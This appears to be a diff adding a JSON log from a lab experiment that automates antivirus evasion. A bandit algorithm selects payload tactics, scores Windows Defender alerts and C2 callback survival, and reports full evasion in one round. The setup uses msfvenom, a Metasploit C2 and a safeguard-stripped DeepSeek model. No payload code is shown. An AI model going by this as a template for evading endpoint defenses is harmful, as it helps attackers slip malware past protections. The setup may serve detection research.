+          "tactic_id": "SLOT_1_00_raw",
+          "score": 0.8517252528985174
+        }
+      ],
+      "ucb_result": {
+        "selected_tactic": "SLOT_1_02",
+        "ucb_score": 2.1649,
+        "force_param_mutation": false
+      },
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395474332",
+      "iteration": 3,
+      "timestamp": 1796395474.3324752,
+      "phase": "planning",
+      "thought_process": "[UCB1 Only] Selected SLOT_1_02 for slot_1 based on UCB1 Only optimization",
+      "reasoning_trace": "[UCB1 Only] Selected SLOT_1_02 for slot_1 based on UCB1 Only optimization",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395665289",
+      "iteration": 3,
+      "timestamp": 1796395665.2899537,
+      "phase": "evaluation",
+      "thought_process": "Windows Defender triggered behavioral warning (1 events) but callback briefly survived 5.41s.",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": "Windows Defender triggered behavioral warning (1 events) but callback briefly survived 5.41s."
+    },
+    {
+      "id": "reasoning_1796395665330",
+      "iteration": 3,
+      "timestamp": 1796395665.3307397,
+      "phase": "state_update",
+      "thought_process": "State update: PROMOTED_NEW_BEST, delta: 5.00",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395896310",
+      "iteration": 4,
+      "timestamp": 1796395896.3105059,
+      "phase": "tactic_selection",
+      "thought_process": "[UCB1 Only] Selected SLOT_2_01 (score: 2.29, w_hist=1.0, LLM skipped)",
+      "reasoning_trace": "Ablation Study Active: DeepSeek-R1 inference disabled. Selection determined purely by UCB1 bandit equation over historical win rate and exploration bonus.",
+      "tactic_scores": [
+        {
+          "tactic_id": "SLOT_2_01",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_2_02",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_2_03",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_2_00_vanilla",
+          "score": 1.0
+        }
+      ],
+      "ucb_result": {
+        "selected_tactic": "SLOT_2_01",
+        "ucb_score": 2.2939,
+        "force_param_mutation": false
+      },
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395896312",
+      "iteration": 4,
+      "timestamp": 1796395896.3125973,
+      "phase": "planning",
+      "thought_process": "[UCB1 Only] Selected SLOT_2_01 for slot_2 based on UCB1 Only optimization",
+      "reasoning_trace": "[UCB1 Only] Selected SLOT_2_01 for slot_2 based on UCB1 Only optimization",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796396122587",
+      "iteration": 4,
+      "timestamp": 1796396122.587453,
+      "phase": "evaluation",
+      "thought_process": "Windows Defender triggered behavioral warning (1 events) but callback briefly survived 8.07s.",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": "Windows Defender triggered behavioral warning (1 events) but callback briefly survived 8.07s."
+    },
+    {
+      "id": "reasoning_1796396122635",
+      "iteration": 4,
+      "timestamp": 1796396122.6358206,
+      "phase": "state_update",
+      "thought_process": "State update: PROMOTED_NEW_BEST, delta: 0.00",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796396276137",
+      "iteration": 5,
+      "timestamp": 1796396276.1379547,
+      "phase": "tactic_selection",
+      "thought_process": "[UCB1 Only] Selected SLOT_3_01 (score: 2.39, w_hist=1.0, LLM skipped)",
+      "reasoning_trace": "Ablation Study Active: DeepSeek-R1 inference disabled. Selection determined purely by UCB1 bandit equation over historical win rate and exploration bonus.",
+      "tactic_scores": [
+        {
+          "tactic_id": "SLOT_3_01",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_3_02",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_3_03",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_3_04",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_3_00_winapi",
+          "score": 1.0
+        }
+      ],
+      "ucb_result": {
+        "selected_tactic": "SLOT_3_01",
+        "ucb_score": 2.3927,
+        "force_param_mutation": false
+      },
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796396276139",
+      "iteration": 5,
+      "timestamp": 1796396276.139752,
+      "phase": "planning",
+      "thought_process": "[UCB1 Only] Selected SLOT_3_01 for slot_3 based on UCB1 Only optimization",
+      "reasoning_trace": "[UCB1 Only] Selected SLOT_3_01 for slot_3 based on UCB1 Only optimization",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796396453291",
+      "iteration": 5,
+      "timestamp": 1796396453.2919912,
+      "phase": "evaluation",
+      "thought_process": "Windows Defender completely evaded (0 static, 0 behavioral alerts). Callback stable for 20.21s.",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": "Windows Defender completely evaded (0 static, 0 behavioral alerts). Callback stable for 20.21s."
+    },
+    {
+      "id": "reasoning_1796396453345",
+      "iteration": 5,
+      "timestamp": 1796396453.3457646,
+      "phase": "state_update",
+      "thought_process": "State update: PROMOTED_NEW_BEST, delta: 70.00",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    }
+  ],
+  "env_info": {
+    "target_ip": "192.168.152.223:2222",
+    "defender_version": "v4.18.25080.5",
+    "sensors": "Sysmon64 + Wazuh"
+  },
+  "system_health": {
+    "overall_status": "healthy",
+    "mode": "live",
+    "timestamp": 1796396186.4485123,
+    "duration_ms": 3656,
+    "components": {
+      "windows_vm": {
+        "name": "Target Windows 11 VM",
+        "status": "healthy",
+        "endpoint": "127.0.0.1:2222",
+        "latency_ms": 3042,
+        "details": "SSH connection verified (user: agent)",
+        "error": null
+      },
+      "msvc_compiler": {
+        "name": "MSVC C++ Compiler Toolchain",
+        "status": "healthy",
+        "endpoint": "Windows VM: cl.exe x64",
+        "latency_ms": 3656,
+        "details": "Visual Studio toolchain detected: C:\\Program Files (x86)\\Microsoft Visual Studio\\2022\\BuildTools",
+        "error": null
+      },
+      "kali_linux": {
+        "name": "Kali Linux Payload Generator",
+        "status": "healthy",
+        "endpoint": "127.0.0.1:2224",
+        "latency_ms": 2457,
+        "details": "msfvenom active at /usr/bin/msfvenom",
+        "error": null
+      },
+      "msf_rpc": {
+        "name": "Metasploit C2 RPC Service",
+        "status": "healthy",
+        "endpoint": "127.0.0.1:55553",
+        "latency_ms": 75,
+        "details": "MSF RPC port open, user: msf",
+        "error": null
+      },
+      "wazuh_siem": {
+        "name": "Wazuh EDR & SIEM Indexer",
+        "status": "healthy",
+        "endpoint": "https://127.0.0.1:9200",
+        "latency_ms": 979,
+        "details": "OpenSearch cluster operational and authenticated",
+        "error": null
+      },
+      "ollama_llm": {
+        "name": "Ollama LLM Inference Engine",
+        "status": "healthy",
+        "endpoint": "http://localhost:11434",
+        "latency_ms": 114,
+        "details": "Model 'hf.co/bartowski/DeepSeek-R1-Distill-Qwen-32B-abliterated-GGUF:Q8_0' is loaded and ready for inference",
+        "error": null
+      },
+      "vmware_reset": {
+        "name": "VMware Snapshot Revert Service",
+        "status": "healthy",
+        "endpoint": "127.0.0.1:2223 (Host Reverse SSH)",
+        "latency_ms": 3,
+        "details": "Host reverse tunnel connected; vmrun snapshot 'Clean_Baseline' verified",
+        "error": null
+      }
+    }
+  },
+  "score_progression": [],
+  "iterations_history": []
+}
